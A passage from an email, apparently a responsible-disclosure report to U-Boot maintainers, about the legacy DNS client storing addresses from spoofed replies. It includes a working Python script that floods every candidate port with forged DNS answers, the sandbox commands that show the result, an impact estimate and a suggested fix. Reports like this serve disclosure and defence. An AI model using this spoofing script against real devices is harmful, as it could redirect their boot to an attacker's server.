+dns boot.example.test bootserver; printenv bootserver
+
+It prints bootserver=203.0.113.66.
+
+Impact
+
+I'd call it medium. It needs CONFIG_CMD_DNS on the legacy stack (37
+defconfigs in rc5 set it without NET_LWIP), a boot flow that uses the
+result, and somebody who can get UDP packets to the board during the
+lookup. If images are signature checked, a wrong server can't supply its
+own image. I only tested the sandbox, not a real board.
+
+Suggested fix
+
+Ignore a reply unless the sender is net_dns_server, the source port is 53
+and the ID is the one that was sent, and pick the ID and the port less
+predictably where the board has a random source. The three checks alone
+already stop a sender that can't fake the server's address.
+
+Tom, Jerome: I sent you this privately in November with a patch. That patch
+was made with AI help, so please ignore it. There's no patch here for that
+reason.
+
+Happy to test a fix.
+
+Reported by Dickson Wu (SEAL & CertiK).
+
+Best,
+Dickson
+
+--00000000000016c9060663c184cb
+Content-Type: text/html; charset="UTF-8"
+Content-Transfer-Encoding: quoted-printable
+
+<html><body><div dir=3D"auto">Hi all,<br><br>The legacy DNS client stores t=
+he address from any DNS reply that reaches the right UDP port. It doesn&#39=
+;t check who sent the reply or whether the ID matches the query. A host tha=
+t never saw the query can decide which address &quot;dns &lt;name&gt; &lt;e=
+nvvar&gt;&quot; stores, and a boot script that uses the variable then talks=
+ to that host&#39;s TFTP, NFS or HTTP server.<br><br>This is the legacy sta=
+ck only (net/dns.c). I haven&#39;t found the problem in the lwIP one.<br><b=
+r>In v2027.01-rc5, net/dns.c:<br><br>- line 125: dns_handler() only compare=
+s the destination port. The sender address, the source port and header-&gt;=
+tid are never looked at.<br>- line 63: the query ID is always the same.<br>=
+- line 45: the port is 1024 + (get_timer(0) % 0x4000), so there are 16384 p=
+ossible ports and the choice follows the time since boot.<br><br>What I ran=
+<br><br>sandbox_defconfig of v2027.01-rc5, using host_lo in a container wit=
+hout network. 127.0.0.53 is the configured DNS server. 127.0.0.66 is anothe=
+r host that isn&#39;t told the port or the ID. It sends one reply with a wr=
+ong ID and a wrong source port to each of the 16384 ports.<br><br>- Only th=
+e real server answers: its address is stored (3 of 3 runs).<br>- The other =
+host sends one reply to a wrong port, then the real server answers: the rea=
+l address is stored (3 of 3).<br>- The other host sends to all ports before=
+ the real server answers: the other host&#39;s address is stored (3 of 3).<=
+br>- The other host keeps sending to all ports and the real server answers =
+after 30 ms: the other host&#39;s address was stored in 3 of 6 runs.<br><br=
+>The third case, to run next to the sandbox binary as root (it binds port 5=
+3):<br><br>import socket, struct, time<br><br>name =3D b&quot;\4boot\7examp=
+le\4test\0&quot;<br><br>def reply(tid, ip):<br>    return (tid + struct.pac=
+k(&quot;&gt;HHHHH&quot;, 0x8180, 1, 1, 0, 0)<br>            + name + struct=
+.pack(&quot;&gt;HH&quot;, 1, 1)<br>            + b&quot;\xc0\x0c&quot; + st=
+ruct.pack(&quot;&gt;HHIH&quot;, 1, 1, 60, 4)<br>            + socket.inet_a=
+ton(ip) + b&quot;\0&quot;)<br><br>dns =3D socket.socket(socket.AF_INET, soc=
+ket.SOCK_DGRAM)<br>dns.bind((&quot;127.0.0.53&quot;, 53))<br>other =3D sock=
+et.socket(socket.AF_INET, socket.SOCK_DGRAM)<br>other.bind((&quot;127.0.0.6=
+6&quot;, 4444))<br><br>print(&quot;ready&quot;, flush=3DTrue)<br>query, boa=
+rd =3D dns.recvfrom(2048)<br>for port in range(1024, 1024 + 0x4000):<br>   =
+ other.sendto(reply(b&quot;\xbe\xef&quot;, &quot;203.0.113.66&quot;), (&quo=
+t;127.0.0.1&quot;, port))<br>    if port % 64 =3D=3D 0:<br>        time.sle=
+ep(0.002)<br>dns.sendto(reply(query[:2], &quot;192.0.2.10&quot;), board)<br=
+><br>And in the sandbox (u-boot -D):<br><br>setenv autoload no; setenv etha=
+ct host_lo; setenv ethrotate no<br>setenv ipaddr 127.0.0.1; setenv netmask =
+255.0.0.0<br>setenv serverip 127.0.0.1; setenv dnsip 127.0.0.53<br>dns boot=
+.example.test bootserver; printenv bootserver<br><br>It prints bootserver=
+=3D203.0.113.66.<br><br>Impact<br><br>I&#39;d call it medium. It needs CONF=
+IG_CMD_DNS on the legacy stack (37 defconfigs in rc5 set it without NET_LWI=
+P), a boot flow that uses the result, and somebody who can get UDP packets =
+to the board during the lookup. If images are signature checked, a wrong se=
+rver can&#39;t supply its own image. I only tested the sandbox, not a real =
+board.<br><br>Suggested fix<br><br>Ignore a reply unless the sender is net_=
+dns_server, the source port is 53 and the ID is the one that was sent, and =
+pick the ID and the port less predictably where the board has a random sour=
+ce. The three checks alone already stop a sender that can&#39;t fake the se=
+rver&#39;s address.<br><br>Tom, Jerome: I sent you this privately in Novemb=
+er with a patch. That patch was made with AI help, so please ignore it. The=
+re&#39;s no patch here for that reason.<br><br>Happy to test a fix.<br><br>=
+Reported by Dickson Wu (SEAL &amp; CertiK).<br><br>Best,<br>Dickson</div></=
+body></html>
+
+--00000000000016c9060663c184cb--
